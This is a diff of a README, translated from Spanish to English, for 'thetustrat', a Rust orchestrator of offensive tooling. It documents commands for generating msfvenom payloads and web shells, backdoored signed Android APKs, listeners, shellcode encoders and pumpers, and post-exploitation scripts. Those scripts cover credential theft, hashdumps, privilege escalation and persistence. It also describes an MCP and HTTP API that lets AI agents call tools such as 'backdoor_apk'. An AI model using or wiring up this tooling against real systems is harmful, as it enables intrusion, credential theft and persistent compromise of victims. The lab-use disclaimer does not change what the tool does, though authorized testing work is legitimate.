@@ -3,68 +3,68 @@
 ![Rust](https://img.shields.io/badge/Rust-1.90%2B-orange?logo=rust&logoColor=white)
 ![Tests](https://img.shields.io/badge/tests-106%20passed-brightgreen)
 ![Clippy](https://img.shields.io/badge/clippy-0%20warnings-brightgreen)
-![Stage](https://img.shields.io/badge/Stage-Fase%202--4%20en%20curso-yellow)
-![License](https://img.shields.io/badge/Legacy-TheFatRat%20GPL--3.0-blue)
+![Stage](https://img.shields.io/badge/Stage-v0.1.0-yellow)
+![Legacy](https://img.shields.io/badge/Legacy-TheFatRat%20GPL--3.0-blue)
 
-**Un orquestador de herramientas ofensivas que falla rápido y con contexto, o entrega un artefacto verificado. Nunca un falso éxito.**
+**An offensive-tooling orchestrator that fails fast with context, or ships a verified artifact. Never a false success.**
 
-`thetustrat` es la reescritura en Rust de la idea de [TheFatRat](https://github.com/Screetsec/TheFatRat) (bash, congelado en 2022): generar payloads con `msfvenom`, empaquetarlos, levantar listeners y automatizar la post-explotación. No es un port 1:1 — es una herramienta nueva que conserva los flujos útiles y descarta lo que ya no funciona.
+`thetustrat` is a Rust rewrite of the idea behind [TheFatRat](https://github.com/Screetsec/TheFatRat) (bash, frozen in 2022): generate payloads with `msfvenom`, package them, start listeners and automate post-exploitation. It is not a 1:1 port — it is a new tool that keeps the flows that still work and drops what no longer does.
 
-> **Solo para laboratorio autorizado.** El uso contra sistemas sin consentimiento mutuo previo es ilegal. Los autores no se hacen responsables de su mal uso. El binario **nunca ejecuta** lo que genera: produce artefactos y scripts, y los verifica sin correrlos.
+> **Authorized lab use only.** Using it against systems without prior mutual consent is illegal. The authors assume no liability for misuse. The binary **never runs** what it generates: it produces artifacts and scripts, and verifies them without executing them.
 
 ---
 
-## Por qué existir, siendo honestos
+## Why it exists, honestly
 
-TheFatRat moría por cuatro motivos, y ninguno era "falta de payloads":
+TheFatRat died of four things, and none of them was "not enough payloads":
 
-| Problema del legacy | Qué hace `thetustrat` |
+| Legacy problem | What `thetustrat` does |
 |---|---|
-| Errores tragados (`>>$log 2>&1` y sigue) | Cada proceso externo devuelve éxito verificado o un error estructurado con comando exacto, cola de stderr y pista de arreglo |
-| "Done!" con archivos de 0 bytes | Post-condiciones por artefacto: magic bytes (`MZ`/`PE\0\0`, ELF, ZIP, Mach-O), tamaño, SHA-256, firmante del APK |
-| Variables sin comillar, temporales predecibles | Specs tipadas que validan en la frontera; runs aislados en `tempdir` con rename atómico |
-| Toolchain bundleado y viejo | `doctor` valida versión mínima, ruta absoluta pineada y permisos; nada bundleado en el repo |
+| Swallowed errors (`>>$log 2>&1` and carry on) | Every external process returns verified success or a structured error with the exact command, a stderr tail and a fix hint |
+| "Done!" with 0-byte files | Per-artifact post-conditions: magic bytes (`MZ`/`PE\0\0`, ELF, ZIP, Mach-O), size, SHA-256, APK signer |
+| Unquoted variables, predictable temp paths | Typed specs validated at the boundary; isolated runs in a `tempdir` with atomic rename |
+| Bundled, stale toolchain | `doctor` checks minimum version, pinned absolute path and permissions; nothing bundled in the repo |
 
-**Lo que Rust no arregla:** el valor real sigue estando en msfvenom, apktool, Flutter y mingw. No hay evasión que valga — MMX/chainxor no superan un EDR moderno; son fiabilidad y reproducibilidad de build, nada más. Si buscas "más potencia ofensiva", este no es tu proyecto.
+**What Rust does not fix:** the real value still lives in msfvenom, apktool, Flutter and mingw. No evasion is worth anything here — MMX/chainxor do not beat a modern EDR; they are build reliability and reproducibility, nothing more. If you are after "more offensive power", this is not your project.
 
-## Comparativa con TheFatRat 1.9.8
+## Compared with TheFatRat 1.9.8
 
-| Capacidad | TheFatRat (bash) | thetustrat |
+| Capability | TheFatRat (bash) | thetustrat |
 |---|---|---|
-| Plataforma del host | Linux (Kali) | macOS · Linux · Windows (binario único) |
-| Payloads msfvenom | Menú interactivo | 11 rutas cerradas, `--dry-run`, `--json` |
-| APK | Inyección smali (rompe con split APKs / firma v2-v3) | Carrier Flutter firmado con keystore propia, cert ≠ debug key |
-| Ejecutables Windows | 1,100 líneas de `echo >> file.c` | Templates C++ reales, flags reproducibles, cross mingw o MSVC vía `vswhere` |
-| Listeners | `.rc` + menú | `.rc` validado, `--launch` solo CLI, `--autorun` de post-explotación |
-| Post-explotación | 5 scripts con módulos borrados de Metasploit | 13 scripts con módulos verificados en master a 2026-12-01 |
-| Encoders | Cadenas shikata aleatorias sin tests | `mmx` y `chainxor` en Rust con 20 tests y contrato de decoder documentado |
-| Errores | Logs enterrados | Códigos estables serializables + agente MCP autocorregible |
-| Agente | — | Servidor MCP (`rmcp`) sobre el mismo core (feature `mcp`) |
-| Procedencia | — | `runs/<id>/manifest.json`: params, versiones, SHA-256, timestamp |
+| Host platform | Linux (Kali) | macOS · Linux · Windows (single binary) |
+| msfvenom payloads | Interactive menu | 11 closed routes, `--dry-run`, `--json` |
+| APK | smali injection (breaks on split APKs / v2-v3 signing) | Flutter carrier signed with your keystore, cert ≠ debug key |
+| Windows executables | 1,100 lines of `echo >> file.c` | Real C++ templates, reproducible flags, cross mingw or MSVC via `vswhere` |
+| Listeners | `.rc` + menu | Validated `.rc`, `--launch` CLI only, post-exploitation `--autorun` |
+| Post-exploitation | 5 scripts referencing deleted Metasploit modules | 13 scripts with modules verified against master on 2026-12-01 |
+| Encoders | Random shikata chains, no tests | `mmx` and `chainxor` in Rust with 20 tests and a documented decoder contract |
+| Errors | Buried logs | Stable serializable codes, self-correcting MCP agents |
+| Agent | — | MCP server (`rmcp`) on the same core (`mcp` feature) |
+| Provenance | — | `runs/<id>/manifest.json`: params, versions, SHA-256, timestamp |
 
-## Instalación
+## Installation
 
-Requisitos: Rust 1.90+ (`rustup`). Las herramientas externas las valida `doctor`, no las instala el build.
+Requirements: Rust 1.90+ (`rustup`). External tools are validated by `doctor`, not installed by the build.
 
 ```bash
-git clone <este repo> && cd thethetustrat
+git clone https://github.com/liusc45/thetustrat && cd thetustrat
 cargo build --release            # → target/release/thetustrat
-cargo test                       # 98 tests, sin red ni msfvenom real
+cargo test                       # 98 tests, no network, no real msfvenom
 ```
 
-Después diagnostica el entorno (sale con código 1 si algo falta):
+Then diagnose the environment (exit code 1 if anything is missing):
 
 ```bash
-thetustrat doctor                    # presencia + permisos + versión mínima de cada tool
-thetustrat doctor --fix              # instala lo que tools.toml pinea (SHA-256) o imprime el comando exacto
-thetustrat doctor --tool msfvenom    # solo una herramienta
+thetustrat doctor                    # presence + permissions + minimum version of every tool
+thetustrat doctor --fix              # installs what tools.toml pins (SHA-256) or prints the exact command
+thetustrat doctor --tool msfvenom    # a single tool
 ```
 
-`THETUSTRAT_HOME` (por defecto `~/.local/share/thetustrat`) guarda toolchain pineado, config y outputs. Nada toca el sistema ni pide root.
+`THETUSTRAT_HOME` (default `~/.local/share/thetustrat`) holds the pinned toolchain, config and outputs. Nothing touches the system or asks for root.
 
-## Uso
+## Usage
 
-Todas las rutas soportan `--dry-run` (imprimen el argv exacto sin ejecutar nada) y `--json` (salida máquina; errores por stderr con código estable).
+Every route supports `--dry-run` (prints the exact argv without running anything) and `--json` (machine output; errors on stderr with a stable code).
 
 ### Payloads (`payload`)
 
@@ -75,21 +75,21 @@ thetustrat payload web_php         --lhost lab.example --lport 8080 --dry-run
 thetustrat payload --lhost 10.0.0.5 --lport 4444 android_apk_raw --json
 ```
 
-Rutas: `windows_x64_exe` · `windows_x86_exe` · `linux_x64_elf` · `android_apk_raw` · `osx_macho` · `web_php` · `web_jsp` · `web_war` · `cmd_sh` · `cmd_pl` · `cmd_py`. La tabla (payload, arch, formato, tipo de verificación) vive en un único sitio: `src/spec.rs`.
+Routes: `windows_x64_exe` · `windows_x86_exe` · `linux_x64_elf` · `android_apk_raw` · `osx_macho` · `web_php` · `web_jsp` · `web_war` · `cmd_sh` · `cmd_pl` · `cmd_py`. The table (payload, arch, format, verification kind) lives in one place: `src/spec.rs`.
 
 ### Listeners (`listen`)
 
 ```bash
-thetustrat listen windows_x64_exe --lhost 10.0.0.5 --lport 4444           # escribe <output_dir>/listeners/<name>.rc
-thetustrat listen web_php --lhost 10.0.0.5 --lport 8080 --launch           # además corre msfconsole -q -r (solo CLI)
+thetustrat listen windows_x64_exe --lhost 10.0.0.5 --lport 4444           # writes <output_dir>/listeners/<name>.rc
+thetustrat listen web_php --lhost 10.0.0.5 --lport 8080 --launch           # also runs msfconsole -q -r (CLI only)
 thetustrat listen windows_x64_exe --lhost 10.0.0.5 --lport 4444 --autorun recon
 ```
 
-El `.rc` se renderiza con valores ya validados: un `\n` dentro de un valor sería un `!cmd` en msfconsole, así que CR/LF/NUL, espacios y prefijo `-`/`!` se rechazan en la frontera. `run -z` (no `exploit -j`) es deliberado: en modo script, `-j` mataría el handler al salir.
+The `.rc` is rendered from already-validated values: a `\n` inside a value would be a `!cmd` in msfconsole, so CR/LF/NUL, whitespace and a leading `-`/`!` are rejected at the boundary. `run -z` (not `exploit -j`) is deliberate: in script mode `-j` would kill the handler on exit.
 
-### Post-explotación (`post`)
+### Post-exploitation (`post`)
 
-Scripts `.rc` para una sesión Meterpreter existente. La única entrada que llega a msfconsole es un **id de sesión numérico**, una dirección de listener ya validada y una IP de DC; nada libre.
+`.rc` scripts for an existing Meterpreter session. The only input that reaches msfconsole is a **numeric session id**, an already-validated listener address and a DC IP; nothing free-form.
 
 ```bash
 thetustrat post recon --session 2 --dry-run
@@ -98,136 +98,136 @@ thetustrat post privesc-windows --lhost 10.0.0.5 --lport 4444 --rhosts 10.0.0.10
 msfconsole -q -r ~/.local/share/thetustrat/output/post/recon.rc
 ```
 
-Catálogo (verificado contra `rapid7/metasploit-framework` master, 2026-12-01):
+Catalog (verified against `rapid7/metasploit-framework` master, 2026-12-01):
 
-| Script | Plataforma | Intrusivo | Requiere | Qué hace |
+| Script | Platform | Intrusive | Requires | What it does |
 |---|---|---|---|---|
 | `sysinfo` | multi | no | — | `sysinfo`, `getuid`, `getpid`, `env` |
-| `recon` | Windows | no | — | VM, usuarios, apps, Chrome/IE, shares, dominios, dispositivos, USB, LNK, SNMP |
+| `recon` | Windows | no | — | VM, users, apps, Chrome/IE, shares, domains, devices, USB, LNK, SNMP |
 | `network` | Windows | no | — | `netstat`/`arp`/`route`, `arp_scanner`, `ping_sweep` |
 | `privesc` | multi | no | — | `getsystem` + `local_exploit_suggester` |
-| `privesc-linux` | Linux | **sí** | `--lhost --lport` | sugerencias + `exploit/linux/local/cve_2026_46300_fragnesia` (LPE kernel 2026) |
-| `privesc-windows` | Windows | **sí** | `--lhost --lport --rhosts` | sugerencias + `exploit/windows/local/ntlm_relay_2_self` (relay a DC → SYSTEM) |
-| `migrate` | Windows | no | — | `post/windows/manage/priv_migrate` (sin el frágil `migrate -n wininit.exe`) |
+| `privesc-linux` | Linux | **yes** | `--lhost --lport` | suggestions + `exploit/linux/local/cve_2026_46300_fragnesia` (2026 kernel LPE) |
+| `privesc-windows` | Windows | **yes** | `--lhost --lport --rhosts` | suggestions + `exploit/windows/local/ntlm_relay_2_self` (relay to the DC → SYSTEM) |
+| `migrate` | Windows | no | — | `post/windows/manage/priv_migrate` (no fragile `migrate -n wininit.exe`) |
 | `credentials` | multi | no | — | Firefox, FileZilla, SSH, ecryptfs, `credential_collector`, autologon, WinSCP, Outlook |
 | `hashdump` | multi | no | — | `smart_hashdump` (Windows) + `hashdump` (Linux) |
 | `linux-recon` | Linux | no | — | VM, `enum_system`, `enum_network`, `enum_configs` |
-| `persist-telemetry` | Windows | **sí** | `--lhost --lport` | `exploit/windows/persistence/telemetry` (tarea CompatTelRunner, SYSTEM) |
-| `persist-bits` | Windows | **sí** | `--lhost --lport` | `exploit/windows/persistence/bits` |
-| `persist-powershell` | Windows | **sí** | `--lhost --lport` | `exploit/windows/persistence/powershell_profile` |
+| `persist-telemetry` | Windows | **yes** | `--lhost --lport` | `exploit/windows/persistence/telemetry` (CompatTelRunner task, SYSTEM) |
+| `persist-bits` | Windows | **yes** | `--lhost --lport` | `exploit/windows/persistence/bits` |
+| `persist-powershell` | Windows | **yes** | `--lhost --lport` | `exploit/windows/persistence/powershell_profile` |
 
-Los módulos con payload corren con `run -j` para no bloquear la consola. Se excluyeron a propósito módulos que **ya no existen** en master (`killfw`, `credential_collector` en su ruta vieja, `env_env`, `enum_patches`) y `pidgin_cred` (app muerta).
+Modules that carry a payload run with `run -j` so they never block the console. Modules that **no longer exist** on master are excluded on purpose (`killfw`, `credential_collector` on its old path, `env_env`, `enum_patches`), as is `pidgin_cred` (dead app).
 
-### Compilar ejecutables Windows (`build`)
+### Compiling Windows executables (`build`)
 
 ```bash
 thetustrat build --target windows-x64-gnu --shellcode sc.bin --dry-run
-thetustrat build --target windows-x86-gnu --shellcode sc.bin --encoder mmx       # x86-only
-thetustrat build --target windows-x64-msvc --shellcode sc.bin                     # solo en host Windows
+thetustrat build --target windows-x86-gnu --shellcode sc.bin --encoder mmx       # x86 only
+thetustrat build --target windows-x64-msvc --shellcode sc.bin                     # Windows host only
 ```
 
-Flags reproducibles (`-Os -s --gc-sections -static-libgcc -static-libstdc++ --no-insert-timestamp -ffile-prefix-map`) → mismo input, mismo SHA-256. Verificación PE sin ejecutar: `MZ` → `PE\0\0` en `0x3c`, `Machine/Magic` coherente con el target. `x64 + mmx` es un error claro, no un build roto.
+Reproducible flags (`-Os -s --gc-sections -static-libgcc -static-libstdc++ --no-insert-timestamp -ffile-prefix-map`) → same input, same SHA-256. PE verification without executing: `MZ` → `PE\0\0` at `0x3c`, `Machine/Magic` consistent with the target. `x64 + mmx` is a clear error, not a broken build.
 
-### Carrier Android (`apk`)
+### Android carrier (`apk`)
 
 ```bash
 export THETUSTRAT_KEYSTORE_PASS='...'
 thetustrat apk --lhost 10.0.0.5 --lport 4444 --keystore ~/.config/thetustrat/carrier.jks --ks-alias carrier
 ```
 
-Genera el payload, lo empaqueta en un proyecto Flutter 3.50.1 (Gradle 9.5.0 + AGP 9.3.1 + SDK 36 + JDK 17 pineados), firma con **tu** keystore y verifica: `apksigner verify` v2+v3, certificado ≠ debug key, `zipalign -P 16`, `aapt2 dump badging`, JAR del payload con SHA-256 coincidente. Las contraseñas viajan **solo por variables de entorno**; un test falla si alguna vez aparece `pass:` en un argv.
+Generates the payload, packs it into a Flutter 3.50.1 project (Gradle 9.5.0 + AGP 9.3.1 + SDK 36 + pinned JDK 17), signs with **your** keystore and verifies: `apksigner verify` v2+v3, certificate ≠ debug key, `zipalign -P 16`, `aapt2 dump badging`, embedded payload JAR with a matching SHA-256. Passwords travel **only through environment variables**; a test fails if `pass:` ever shows up in an argv.
 
-### Utilidades
+### Utilities
 
 ```bash
-thetustrat verify shell.exe          # tipo por magic bytes, bytes, SHA-256, cabecera PE (offset, machine, arch)
+thetustrat verify shell.exe          # type by magic bytes, size, SHA-256, PE header (offset, machine, arch)
 thetustrat pump sc.bin --target 1048576 --max 268435456
-thetustrat config                    # configuración efectiva (TOML)
+thetustrat config                    # effective configuration (TOML)
 ```
 
-Cada artefacto publicado se registra en `runs/<id>/manifest.json` (parámetros, versiones de tools, SHA-256, timestamp): cadena de custodia para el informe del engagement y forma de comprobar idempotencia sin re-ejecutar.
+Every published artifact is recorded in `runs/<id>/manifest.json` (parameters, tool versions, SHA-256, timestamp): chain of custody for the engagement report and a way to check idempotency without re-running.
 
-## Arquitectura
+## Architecture
 
 ```
 src/
-  main.rs / commands.rs / cli.rs   parseo, handlers, presentación (único sitio que imprime)
-  spec.rs        rutas cerradas → payload/arch/formato; Lhost RFC 1123; deny_unknown_fields
-  exec.rs        runner ÚNICO: tokio::process, process_group, timeout → kill de grupo,
-                 env_clear + PATH sintético, cwd=tempdir, stdout/stderr leídos en concurrente
-  verify.rs      post-condiciones por tipo de artefacto
-  tools.rs       tools.toml embebido (include_str!), resolución absoluta, versión mínima
-  msfvenom.rs    adapter spec → argv; generate + verify + publish atómico
-  listener.rs    .rc renderizado con validación anti-inyección; AutoRunScript
-  post.rs        catálogo de post-explotación; líneas fijas + parámetros tipados
-  cpp.rs         templates C++ + encoders; mingw / MSVC (vswhere)
-  flutter.rs     carrier Flutter, pins, sign+verify
-  apk.rs         fachada flutter | apktool
-  doctor.rs      checks por versión + --fix
-  manifest.rs    procedencia por run
-  mmx.rs         encoder XOR por qwords (8 tests)
-  chainxor.rs    XOR encadenado con difusión, semilla, badchars (12 tests)
-  pump.rs        pumper std puro, atómico (7 tests)
-  mcp.rs         servidor MCP sobre el mismo core (feature `mcp`)
-  http.rs        axum: MCP Streamable HTTP + API JSON /v1, gate de token/loopback (feature `http`)
+  main.rs / commands.rs / cli.rs   parsing, handlers, presentation (the only place that prints)
+  spec.rs        closed routes → payload/arch/format; RFC 1123 Lhost; deny_unknown_fields
+  exec.rs        the SINGLE runner: tokio::process, process_group, timeout → group kill,
+                 env_clear + synthetic PATH, cwd=tempdir, stdout/stderr drained concurrently
+  verify.rs      post-conditions per artifact kind
+  tools.rs       tools.toml embedded (include_str!), absolute resolution, minimum version
+  msfvenom.rs    spec → argv adapter; generate + verify + atomic publish
+  listener.rs    anti-injection .rc rendering; AutoRunScript
+  post.rs        post-exploitation catalog; fixed lines + typed parameters
+  cpp.rs         C++ templates + encoders; mingw / MSVC (vswhere)
+  flutter.rs     Flutter carrier, pins, sign+verify
+  apk.rs         flutter | apktool facade
+  doctor.rs      version checks + --fix
+  manifest.rs    per-run provenance
+  mmx.rs         qword XOR encoder (8 tests)
+  chainxor.rs    chained XOR with diffusion, seed, badchars (12 tests)
+  pump.rs        pure std pumper, atomic (7 tests)
+  mcp.rs         MCP server on the same core (`mcp` feature)
+  http.rs        axum: MCP Streamable HTTP + `/v1` JSON API, token/loopback gate (`http` feature)
 templates/       listener.rc.j2, cpp/*, flutter_carrier/**
-lab/             Dockerfile Kali + Metasploit pineado, compose; E2E `--ignored`
+lab/             Kali + pinned Metasploit Dockerfile, compose; `--ignored` E2E
 ```
 
-Reglas que sostienen el diseño: nada imprime por debajo del límite CLI (pureza de stdio para MCP); un solo dueño de la ejecución de procesos; sin `trait Adapter` hasta que exista un segundo generador real; `#![forbid(unsafe_code)]`; archivos ≤ 400 líneas.
+Rules that hold the design together: nothing prints below the CLI boundary (stdio purity for MCP); a single owner of process execution; no `trait Adapter` until a second real generator exists; `#![forbid(unsafe_code)]`; files ≤ 400 lines.
 
-## Modelo de seguridad
+## Security model
 
-- **Frontera MCP/CLI → spec**: enums cerrados, `u16`, RFC 1123 estricto, rechazo de `\r\n\0`, prefijo `-` (argument injection) y `..`/separadores en nombres de salida.
-- **Spec → argv**: arrays, nunca `sh -c`. Escapado contextual en templates.
-- **Toolchain**: ruta absoluta canonicalizada, ownership + `mode & 0o022 == 0`, descargas con SHA-256, `tools.toml` embebido en el binario.
-- **Secretos**: keystores fuera del repo, `--ks-pass env:`/archivo 0600, redactor de argv/stderr antes de logs y respuestas.
-- **MCP nunca ejecuta**: sin `msfconsole`, sin `doctor --fix`, sin `pump`; salidas confinadas (canonicalize + `O_NOFOLLOW`); semáforo de builds.
-- **Limitaciones declaradas**: roundtrips reales (decodificar y correr un payload) solo en `lab/` o VM de laboratorio; CI nunca ejecuta artefactos.
+- **MCP/CLI → spec boundary**: closed enums, `u16`, strict RFC 1123, rejection of `\r\n\0`, a leading `-` (argument injection) and `..`/separators in output names.
+- **Spec → argv**: arrays, never `sh -c`. Contextual escaping in templates.
+- **Toolchain**: canonical absolute path, ownership + `mode & 0o022 == 0`, SHA-256 downloads, `tools.toml` embedded in the binary.
+- **Secrets**: keystores outside the repo, `--ks-pass env:`/0600 file, argv/stderr redaction before logs and responses.
+- **MCP never executes**: no `msfconsole`, no `doctor --fix`, no `pump`; confined outputs (canonicalize + `O_NOFOLLOW`); build semaphore.
+- **Declared limits**: real roundtrips (decoding and running a payload) happen only in `lab/` or a lab VM; CI never executes artifacts.
 
-## Laboratorio
+## Lab
 
 ```bash
 docker compose -f lab/compose.yml run --rm lab cargo test -- --ignored --nocapture
 ```
 
-Construye una imagen Kali con Metasploit y mingw pineados y corre los E2E que necesitan `msfvenom` real. Sin red (`network_mode: none`).
+Builds a Kali image with pinned Metasploit and mingw and runs the E2E tests that need a real `msfvenom`. No network (`network_mode: none`).
 
-## MCP y API HTTP (axum)
+## MCP and HTTP API (axum)
 
-El mismo core se sirve de dos formas, siempre bajo las mismas reglas (nunca ejecuta artefactos):
+The same core is served two ways, always under the same rules (it never executes artifacts):
 
 ```bash
-thetustrat mcp                              # stdio, para opencode/Claude Desktop (feature `mcp`)
-thetustrat serve --addr 127.0.0.1:8787      # axum: MCP Streamable HTTP en /mcp + API JSON en /v1 (feature `http`)
-THETUSTRAT_HTTP_TOKEN=... thetustrat serve --addr 0.0.0.0:8787   # fuera de loopback exige token
+thetustrat mcp                              # stdio, for opencode/Claude Desktop (`mcp` feature)
+thetustrat serve --addr 127.0.0.1:8787      # axum: MCP Streamable HTTP at /mcp + JSON API at /v1 (`http` feature)
+THETUSTRAT_HTTP_TOKEN=... thetustrat serve --addr 0.0.0.0:8787   # outside loopback requires a token
 ```
 
-| Método | Ruta | Body | Devuelve |
+| Method | Route | Body | Returns |
 |---|---|---|---|
 | GET | `/health` | — | `{ ok, name, version }` |
-| GET | `/v1/payloads` | — | tabla de rutas (la misma de `spec.rs`) |
-| GET | `/v1/doctor` | — | reporte de herramientas (solo lectura) |
-| POST | `/v1/payload` | `{ route, lhost, lport, encoder?, out? }` | artefacto verificado con SHA-256 |
-| POST | `/v1/listener` | `{ route, lhost, lport, name }` | `.rc` escrito (nunca lanza msfconsole) |
-| POST | `/v1/post` | `{ script, session?, lhost?, lport?, rhosts? }` | `.rc` de post-explotación + contenido |
-| POST | `/v1/apk` | `{ lhost, lport, keystore, ks_alias, store_pass_env?, key_pass_env?, out? }` | APK firmado y verificado |
+| GET | `/v1/payloads` | — | route table (the one from `spec.rs`) |
+| GET | `/v1/doctor` | — | tool report (read-only) |
+| POST | `/v1/payload` | `{ route, lhost, lport, encoder?, out? }` | verified artifact with SHA-256 |
+| POST | `/v1/listener` | `{ route, lhost, lport, name }` | written `.rc` (never launches msfconsole) |
+| POST | `/v1/post` | `{ script, session?, lhost?, lport?, rhosts? }` | post-exploitation `.rc` + content |
+| POST | `/v1/apk` | `{ lhost, lport, keystore, ks_alias, store_pass_env?, key_pass_env?, out? }` | signed, verified APK |
 | POST | `/mcp` | JSON-RPC | MCP Streamable HTTP: `doctor`, `list_payloads`, `generate_payload`, `create_listener`, `backdoor_apk` |
 
-Seguridad del front end: campos desconocidos se rechazan (`deny_unknown_fields`), sin token solo se permite bind a loopback y se rechaza cualquier bind externo sin `THETUSTRAT_HTTP_TOKEN`, `Host` allowlist contra DNS rebinding, semáforo de 2 builds concurrentes, errores con `code` estable para que un agente se autocorrija. Las contraseñas de keystore **nunca** viajan en el body: solo el nombre de la variable de entorno.
+Front-end security: unknown fields are rejected (`deny_unknown_fields`), without a token only loopback binds are allowed and any external bind without `THETUSTRAT_HTTP_TOKEN` is refused, `Host` allowlist against DNS rebinding, a 2-concurrent-build semaphore, errors with a stable `code` so an agent can self-correct. Keystore passwords **never** travel in the body: only the environment variable name.
 
-Complementario al plugin MCP oficial de msfconsole (`load mcp`), que opera dentro de una consola en marcha.
+Complementary to Metasploit's official MCP plugin (`load mcp`), which operates inside a running console.
 
-## Hoja de ruta
+## Roadmap
 
-- [x] Fase 0-1: diagnóstico, fundación, 62 tests
-- [x] Fase 2: listener, manifest, `doctor --fix`, `verify`, pump CLI, carrier Flutter
-- [x] Fase 3: `build cpp`, `mmx`, `chainxor`, post-explotación actualizada a 2026
-- [x] Fase 4: servidor MCP stdio + axum (`/mcp` Streamable HTTP, `/v1` JSON) — 106 tests con `--features http`
-- [ ] Skill de opencode (`skills/thetustrat/SKILL.md`)
-- [ ] Rutas apktool-injection, adapter Sliver/Donut (aquí nace el `trait Adapter` si hace falta)
-- [ ] Flags msfvenom pendientes: `-b` badchars, `-i` iteraciones, `-n` nopsled; perfiles HTTP maleables de 6.5
+- [x] Phases 0-1: diagnosis, foundation, 62 tests
+- [x] Phase 2: listener, manifest, `doctor --fix`, `verify`, pump CLI, Flutter carrier
+- [x] Phase 3: `build cpp`, `mmx`, `chainxor`, post-exploitation updated to 2026
+- [x] Phase 4: MCP stdio server + axum (`/mcp` Streamable HTTP, `/v1` JSON) — 106 tests with `--features http`
+- [ ] opencode skill (`skills/thetustrat/SKILL.md`)
+- [ ] apktool-injection route, Sliver/Donut adapters (this is where `trait Adapter` is born if needed)
+- [ ] Pending msfvenom flags: `-b` badchars, `-i` iterations, `-n` nopsled; 6.5 malleable HTTP profiles
 
-## Créditos y licencia
+## Credits and license
 
-Idea y flujos originales: **TheFatRat** por Edo Maland ~ @screetsec (GPL-3.0). Los planes y revisiones multi-agente que llevaron a este diseño están en `PLAN.md` y `reviews/`. Metasploit es un proyecto de Rapid7; Flutter, de Google. Todo el código de `thetustrat` es nuevo.
+Original idea and flows: **TheFatRat** by Edo Maland ~ @screetsec (GPL-3.0). The multi-agent plans and reviews behind this design live in `PLAN.md` and `reviews/`. Metasploit is a Rapid7 project; Flutter is a Google project. All `thetustrat` code is new.
